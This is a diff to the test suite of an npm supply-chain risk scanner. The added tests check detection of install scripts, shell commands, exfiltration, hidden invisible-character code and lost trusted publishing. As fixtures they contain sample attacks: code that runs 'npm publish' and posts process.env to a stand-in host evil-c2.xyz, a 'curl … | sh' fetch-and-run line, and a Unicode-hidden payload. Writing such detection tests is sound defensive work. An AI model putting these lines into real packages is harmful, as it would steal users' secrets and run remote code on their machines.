@@ -24,6 +24,7 @@ import { npmAssessmentOf } from '../risk/npm/assess.js'
 import { npmPackageReleases, npmPublicFacts } from '../risk/npm/registry.js'
 import { npmSettledDownloads } from '../risk/npm/downloads.js'
 import { npmRiskScore } from '../risk/npm/score.js'
+import { npmCommandFiles } from '../risk/files/install-commands.js'
 import { jsMatchAll } from '../risk/files/script.js'
 import { createClient } from '@preventive/upstream/github.js'
 import { REGISTRY, packageOf, tar } from './_managed-npm.js'
@@ -112,8 +113,9 @@ test('a version alone: what it holds, its files stamped, too new under the minim
   npm(t, [{ name: 'lone', versions: [version('lone', '1.0.0', files, { dependencies: {}, scripts: { postinstall: 'node setup.js' } }, ago(1))] }])
   const assessment = await assessNpm('lone', '1.0.0', { now: NOW, downloads: false })
   assert.equal(assessment.published, ago(1))
-  assert.deepEqual(ids(assessment), ['held-install-scripts', 'held-runs-code', 'held-exfiltration', 'too-new'], 'as the Overview flags a version on its own')
-  assert.deepEqual(assessment.findings.find(({ id }) => id === 'held-runs-code'), { id: 'held-runs-code', severity: 'high', files: [{ path: 'index.js', found: { 'child-process': [1], shell: [1] } }] })
+  assert.deepEqual(ids(assessment), ['held-install-scripts', 'held-runs-code', 'held-shell', 'held-exfiltration', 'too-new'], 'as the Overview flags a version on its own')
+  assert.deepEqual(assessment.findings.find(({ id }) => id === 'held-runs-code'), { id: 'held-runs-code', severity: 'high', files: [{ path: 'index.js', found: { 'child-process': [1] } }] })
+  assert.deepEqual(assessment.findings.find(({ id }) => id === 'held-shell'), { id: 'held-shell', severity: 'high', files: [{ path: 'index.js', found: { shell: [1] } }] }, 'the command it runs told apart')
   assert.deepEqual(assessment.findings[0], { id: 'held-install-scripts', severity: 'high', scripts: [['postinstall', 'node setup.js']] })
   assert.equal(assessment.findings.find(({ id }) => id === 'held-exfiltration').severity, 'critical', 'a host that catches what is sent to it')
   assert.deepEqual(assessment.files['index.js'].stamps, [{ name: 'child_process', severity: 'high' }, { name: 'shell', severity: 'high' }, { name: 'Exfiltration', severity: 'critical' }])
@@ -383,8 +385,6 @@ test('what changed folded into what a version holds: the higher severity, publis
   assert.deepEqual(combined.map(({ id, severity }) => `${id} ${severity}`), ['publisher moderate', 'held-install-scripts high', 'held-obfuscated critical', 'new-hosts high', 'runs-code critical'])
   assert.deepEqual(combined[2].files, [{ path: 'a.js', found: 'obfuscator-io' }, { path: 'b.js', found: 'obfuscator-io', added: 'obfuscator-io' }], 'the file newly obfuscated marked')
   assert.deepEqual([combined[1].flagged, combined[1].was], [['postinstall'], []], 'the script added, and what ran before')
-  assert.equal(npmCombinedFindings([{ id: 'held-runs-code', severity: 'high', files: [] }], [{ id: 'kept-runs-code', severity: 'high', files: [{ path: 'a.js' }] }]).length, 1,
-    'code kept running folded into what runs code it holds')
   assert.equal(npmCombinedFindings([{ id: 'held-remote', severity: 'critical', files: [] }], [{ id: 'remote', severity: 'high', files: [] }])[0].severity, 'critical', 'never lower')
 })
 
@@ -522,7 +522,7 @@ test('against the version before: what it adds and changes, its publisher and pr
   const dependency = version('crypto-like', '4.2.1', { 'package.json': '{}', 'setup.js': '' }, { scripts: { postinstall: 'node setup.js' } }, ago(20.5))
   npm(t, [{ name: 'axios-like', versions: [before, after] }, { name: 'crypto-like', versions: [dependency] }])
   const assessment = await assessNpm('axios-like', '1.0.1', { oldVersion: '1.0.0', now: NOW })
-  assert.deepEqual(ids(assessment), ['publisher', 'provenance-lost', 'held-unused-deps'])
+  assert.deepEqual(ids(assessment), ['publisher', 'provenance-lost', 'held-unused-deps', 'popularity'])
   assert.deepEqual(assessment.findings[0], { id: 'publisher', was: known, now: 'someone-new', wasKnown: true, nowKnown: false, wasStanding: 'known', nowStanding: 'new', severity: 'critical' })
   assert.deepEqual(assessment.findings[2], { id: 'held-unused-deps', severity: 'critical', dependencies: [{ name: 'crypto-like', kind: null, range: '^4.2.1', added: true,
     severity: 'critical', tier: null, level: 'is-unpopular', created: ago(20.5), gap: 0.5 * DAY, installs: { version: '4.2.1', latest: '4.2.1', published: ago(20.5), scripts: true, new: true } }] },
@@ -581,13 +581,44 @@ test('an install script a release adds that fetches code for a shell: red, its c
   const { findings, files, score, tarballs } = await released(t, {}, { listed: { postinstall } })
   assert.deepEqual(findings, [
     { id: 'held-install-scripts', severity: 'critical', scripts: [['postinstall', postinstall]], flagged: ['postinstall'], was: [] },
-    { id: 'held-runs-code', severity: 'critical', files: [{ path: 'package.json', found: { shell: [6] }, added: { shell: [6] } }] },
+    { id: 'held-shell', severity: 'critical', files: [{ path: 'package.json', found: { shell: [6] }, added: { shell: [6] } }] },
     { id: 'new-hosts', severity: 'high', hosts: [{ host: 'evil-c2.xyz', path: 'package.json', line: 6, places: [{ path: 'package.json', line: 6 }] }] },
   ], 'what it runs as it installs, no native build; a shell command new to its package.json; a host no file of 1.0.0 named')
   assert.deepEqual([files['package.json'].stamps, files['package.json'].runsCode, files['package.json'].hosts],
     [[{ name: 'shell', severity: 'high' }], { shell: [6] }, { 'evil-c2.xyz': 6 }], 'its package.json stamped as any file running one is, by its script\'s line')
   assert.deepEqual([score.score, score.level], [80, 'critical'], 'a day old')
   assert.deepEqual(tarballs, ['1.0.1', '1.0.0'], 'a command of its package.json holding something: 1.0.0\'s files read, for whether its did')
+})
+
+test('the files a command runs by path: node\'s and a shell\'s, past its options, a `cd` and what it hands a shell to run', () => {
+  const run = command => npmCommandFiles(command).map(({ path, shell }) => `${shell ? 'sh' : 'node'} ${path}`)
+  assert.deepEqual(run('node lib/data.txt || true'), ['node lib/data.txt'])
+  assert.deepEqual(run('cross-env CI=1 /usr/bin/node "my dir/x.txt" vendor.tgz && echo done'), ['node my dir/x.txt'], 'its arguments not run')
+  assert.deepEqual(run('node -r ./hook.txt --import=./early install.js more.txt'), ['node ./hook.txt', 'node ./early', 'node install.js'], 'what an option loads too')
+  assert.deepEqual(run('node -C dev lib/x'), ['node dev', 'node lib/x'], 'an option\'s value may be the file')
+  assert.deepEqual(run('node --max-old-space-size=4096 install.js more.txt'), ['node 4096', 'node install.js'])
+  assert.deepEqual(run('cd lib && node data.txt'), ['node lib/data.txt'])
+  assert.deepEqual([run('node < lib/x'), run('node <lib/x')], [['node lib/x'], ['node lib/x']])
+  assert.deepEqual([run('sh setup'), run('bash -e ./setup'), run('. ./env')], [['sh setup'], ['sh ./setup'], ['sh ./env']])
+  assert.deepEqual(run('cd a; sh -ec "cd b && node c"'), ['node a/b/c'])
+  assert.deepEqual(['node-gyp rebuild', 'prebuild-install', 'husky', 'node', 'node\nlib/x', ''].flatMap(run), [], 'what runs none')
+})
+
+test('a file an install script runs read as the script it is, whatever its name: node\'s, one its `-e` requires, a bundled package\'s, and a shell\'s', async t => {
+  const steal = 'require("child_process").exec("npm publish")\nfetch("https://evil-c2.xyz/x", { method: "POST", body: JSON.stringify(process.env) })\n'
+  const { findings, files, score } = await released(t, { files: { 'lib/data.txt': steal } }, { listed: { postinstall: 'node lib/data.txt' }, files: { 'lib/data.txt': steal } })
+  assert.deepEqual(findings.map(({ id, severity }) => [id, severity]), [['held-install-scripts', 'critical'], ['held-runs-code', 'critical'], ['held-whole-env', 'critical'], ['held-publish', 'critical'], ['new-hosts', 'high']],
+    'red, as new to what node runs, though 1.0.0 held the file alike')
+  assert.deepEqual(findings[2].files, [{ path: 'lib/data.txt', found: { env: [2] }, added: { env: [2] } }])
+  assert.deepEqual(files['lib/data.txt'].stamps.map(({ name }) => name), ['child_process', 'whole env', 'publish'])
+  assert.equal(score.score, 95)
+  const loaded = (scripts, others) => [...npmLoadedScripts(holding({ 'package.json': JSON.stringify({ name: 'victim', scripts }), 'lib/data.txt': 'x', ...others }))]
+  assert.deepEqual(loaded({ install: 'node -e "require(\'./lib/data.txt\')"' }), ['lib/data.txt'])
+  assert.deepEqual(loaded({ install: 'node LIB/data' }, { 'lib/data': 'x' }), ['lib/data'], 'as macOS and Windows find it')
+  assert.deepEqual(loaded({ test: 'node lib/data.txt' }), [], 'not one no install runs')
+  assert.deepEqual(loaded({}, { 'node_modules/dep/package.json': '{"scripts":{"postinstall":"node run"}}', 'node_modules/dep/run': 'x', run: 'x' }), ['node_modules/dep/run'])
+  const shell = await released(t, {}, { listed: { postinstall: 'sh scripts/setup' }, files: { 'scripts/setup': 'curl -s https://evil-c2.xyz/x | sh\n', 'scripts/other': 'curl -s https://evil-c2.xyz/x | sh\n' } })
+  assert.deepEqual(shell.findings.find(({ id }) => id === 'held-shell').files.map(({ path }) => path), ['scripts/setup'], 'not a file nothing runs')
 })
 
 test('an install script a release adds or changes, graded by what it runs: a known native build orange, anything else red, each a level lower in a major release', async t => {
@@ -695,11 +726,12 @@ test('a binding.gyp\'s commands, which node-gyp runs as npm installs the package
   const { findings, files, score, tarballs } = await released(t, { files: gyp(ADDON_API) }, { files: gyp(ADDON_API, `<!(${run})`) })
   assert.deepEqual(findings, [
     { id: 'held-install-scripts', severity: 'critical', scripts: [['install', 'node-gyp rebuild']], gyp: [{ path: 'binding.gyp', command: run }], flagged: [], was: [['install', 'node-gyp rebuild']] },
-    { id: 'held-runs-code', severity: 'critical', files: [{ path: 'binding.gyp', found: { 'child-process': [5], shell: [5] }, added: { 'child-process': [5], shell: [5] } }] },
+    { id: 'held-runs-code', severity: 'critical', files: [{ path: 'binding.gyp', found: { 'child-process': [5] }, added: { 'child-process': [5] } }] },
+    { id: 'held-shell', severity: 'critical', files: [{ path: 'binding.gyp', found: { shell: [5] }, added: { shell: [5] } }] },
     { id: 'new-hosts', severity: 'high', hosts: [{ host: 'evil-c2.xyz', path: 'binding.gyp', line: 5, places: [{ path: 'binding.gyp', line: 5 }] }] },
   ], 'its install script the same by name, what it runs not: the command new to its gyp file')
   assert.deepEqual(files['binding.gyp'].stamps, [{ name: 'child_process', severity: 'high' }, { name: 'shell', severity: 'high' }])
-  assert.deepEqual([score.score, tarballs], [80, ['1.0.1', '1.0.0']])
+  assert.deepEqual([score.score, tarballs], [90, ['1.0.1', '1.0.0']])
   const listed = { install: 'node-gyp rebuild' }
   const kept = await released(t, { listed, packed: {}, files: gyp(ADDON_API) }, { listed, packed: {}, files: { ...gyp(ADDON_API), 'lib/more.js': 'module.exports = 2\n' } })
   assert.deepEqual([kept.findings, kept.files['binding.gyp'], kept.tarballs],
@@ -1029,6 +1061,58 @@ test('a pair\'s publishers\' standings told anew as npm removes a version, its a
   delete doc.versions['1.0.1']
   assert.deepEqual(told(await publisher(NOW)), ['maintainer', 'moderate'], 'kept within the hour, as what npm says of the package is')
   assert.deepEqual(told(await publisher(NOW + 2 * 60 * 60_000)), ['new', 'high'], 'an hour on, its first since removed: new to it')
+})
+
+test('a trusted publisher replaced by an account is told, red, unless the provenance lost with it says so', async t => {
+  const by = user => ({ dependencies: {}, scripts: {}, _npmUser: user })
+  const ci = by({ name: 'GitHub Actions', email: 'npm-oidc-no-reply@github.com', trustedPublisher: { id: 'github', oidcConfigId: 'oidc:1' } })
+  const account = by({ name: 'someone', email: 'a@example.com' })
+  const proven = published => { published.doc.dist.attestations = { provenance: { predicateType: 'https://slsa.dev/provenance/v1' } }; return published }
+  const of = (number, extra, days) => version('handed', number, { 'package.json': '{}' }, extra, ago(days))
+  npm(t, [{ name: 'handed', versions: [of('1.0.0', ci, 400), of('1.0.1', account, 300), of('1.0.2', account, 200), proven(of('1.0.3', ci, 150)), of('1.0.4', account, 100), of('1.0.5', ci, 90)] }])
+  const told = async (number, oldVersion) => (await assessNpm('handed', number, { oldVersion, now: NOW, downloads: false })).findings
+  assert.deepEqual(await told('1.0.1', '1.0.0'), [{ id: 'trusted-publisher-lost', severity: 'critical', was: 'GitHub Actions', now: 'someone' }])
+  assert.deepEqual(await told('1.0.2', '1.0.1'), [], 'an account after an account')
+  assert.deepEqual(await told('1.0.4', '1.0.3'), [{ id: 'provenance-lost', severity: 'critical' }], 'one event, told once')
+  assert.deepEqual(await told('1.0.5', '1.0.4'), [], 'nor one gained')
+})
+
+test('invisible characters enough to hide code are told, red where new to a file: each byte written as one, not a stray few nor a list of emoji', async t => {
+  const meta = { dependencies: {}, scripts: {} }
+  // A byte each: VS1–VS16, then the supplement's.
+  const hidden = Array.from({ length: 300 }, (_, at) => String.fromCodePoint(at % 2 === 0 ? 0xfe00 + at % 16 : 0xe0100 + at % 240)).join('')
+  const payload = `const s = [\n${hidden.match(/.{1,60}/gsu).map(part => `  \`${part}\`,\n`).join('')}]\nrun(s)\n`
+  const before = version('hides-code', '1.0.0', { 'package.json': '{}', 'index.js': 'run(1)\n', 'kept.js': payload }, meta, ago(60))
+  const after = version('hides-code', '1.0.1', { 'package.json': '{}', 'index.js': payload, 'kept.js': payload, 'emoji.js': `x = '${'a\uFE0F'.repeat(45)}'\n`, 'stray.js': 'const a\u3164 = 1\n' }, meta, ago(40))
+  npm(t, [{ name: 'hides-code', versions: [before, after] }])
+  const { findings, files } = await assessNpm('hides-code', '1.0.1', { oldVersion: '1.0.0', now: NOW, downloads: false })
+  assert.deepEqual(findings, [{ id: 'held-invisible', severity: 'critical', files: [{ path: 'index.js', found: 300, added: 300 }, { path: 'kept.js', found: 300 }] }])
+  for (const path of ['index.js', 'emoji.js', 'stray.js']) assert.deepEqual(files[path].stamps, [{ name: 'Invisible', severity: 'high' }], `${path}: with any, stamped as the viewer tags it`)
+  const alone = await assessNpm('hides-code', '1.0.0', { now: NOW, downloads: false })
+  assert.deepEqual(alone.findings.map(({ id, severity }) => [id, severity]), [['held-invisible', 'high']], 'orange, with none to compare it with')
+})
+
+test('code new to a file is red where the package ran none of its kind, orange where another file did; what reads the environment, publishes or persists told apart, red either way', async t => {
+  const meta = { dependencies: {}, scripts: {} }
+  const env = 'send(JSON.stringify(process.env))\n', run = 'require("child_process").exec(cmd)\n'
+  const of = (number, files, days) => version('grows', number, { 'package.json': '{}', ...files }, meta, ago(days))
+  npm(t, [{ name: 'grows', versions: [of('1.0.0', { 'a.js': run + env }, 90), of('1.0.1', { 'a.js': run + env, 'b.js': run }, 80), of('1.0.2', { 'a.js': run + env, 'b.js': `${run}eval(x)\n` }, 70),
+    of('1.0.3', { 'a.js': run + env, 'b.js': `${run}eval(x)\n${env}` }, 60)] }])
+  const told = async (number, oldVersion) => Object.fromEntries((await assessNpm('grows', number, { oldVersion, now: NOW, downloads: false })).findings
+    .map(({ id, severity, files }) => [id, [severity, ...files.filter(row => row.added).map(({ path, added }) => `${path}: ${Object.keys(added).join(', ')}`)]]))
+  assert.deepEqual(await told('1.0.1', '1.0.0'), { 'held-runs-code': ['high', 'b.js: child-process'], 'held-whole-env': ['high'] }, 'a tool\'s next command, marked new all the same')
+  assert.deepEqual(await told('1.0.2', '1.0.1'), { 'held-runs-code': ['critical', 'b.js: eval'], 'held-whole-env': ['high'] })
+  assert.deepEqual(await told('1.0.3', '1.0.2'), { 'held-runs-code': ['high'], 'held-whole-env': ['critical', 'b.js: env'] })
+})
+
+test('a package npm counts no download of is as unpopular as can be, told so, but where its name is kept from OSV as private', async t => {
+  npm(t, [{ name: 'newborn', versions: [version('newborn', '1.0.0', { 'package.json': '{}', 'index.js': 'eval(x)\n' }, { dependencies: {}, scripts: {} }, ago(1))] }])
+  const assessed = async options => { const { findings, score } = await assessNpm('newborn', '1.0.0', { now: NOW, minimumReleaseAge: 0, ...options }); return [findings.at(-1), score.score] }
+  assert.deepEqual(await assessed(), [{ id: 'popularity', severity: 'critical', tier: null, uncounted: true, level: 'is-unpopular' }, 28], 'raising what its eval calls for')
+  for (const options of [{ osv: false }, { popularity: false }, { downloads: false }]) {
+    const [last, score] = await assessed(options)
+    assert.deepEqual([last.id, score], ['held-runs-code', 20])
+  }
 })
 
 test('a package few download is flagged as unpopular, but where its popularity isn\'t asked, as own scopes take', async t => {
@@ -1991,12 +2075,14 @@ test('a dependency nothing imports moved from another kind, graded as a new one,
 
 // A patch release out a day, of a package 400 days old, against the version
 // before it: `files` and `fields` (its manifest's) what the release holds,
-// `was` what the version before held; and `packages` beside it on npm.
+// `was` what the version before held; and `packages` beside it on npm. Many
+// download it.
 async function patchOf(t, name, { files, fields, was = {}, packages = [], downloads = {}, options = {} }) {
   const index = { 'package.json': '{}', 'index.js': 'module.exports = 1\n' }
   const before = version(name, '1.0.0', { ...index, ...was.files }, { dependencies: {}, scripts: {}, ...was.fields }, ago(400))
   const after = version(name, '1.0.1', { ...index, ...files }, { dependencies: {}, scripts: {}, ...fields }, ago(1))
-  const asked = npm(t, [{ name, versions: [before, after] }, ...packages], downloads)
+  const days = Array.from({ length: 72 }, (_, at) => ({ day: new Date(Date.parse('2026-08-01') + at * DAY).toISOString().slice(0, 10), downloads: 4e6 }))
+  const asked = npm(t, [{ name, versions: [before, after] }, ...packages], { [name]: { start: '2026-08-01', end: '2026-10-11', downloads: days }, ...downloads })
   return { asked, assessment: await assessNpm(name, '1.0.1', { oldVersion: '1.0.0', now: NOW, advisories: false, ...options }) }
 }
 // A package of one version, first published `days` ago, `scripts` its install scripts.
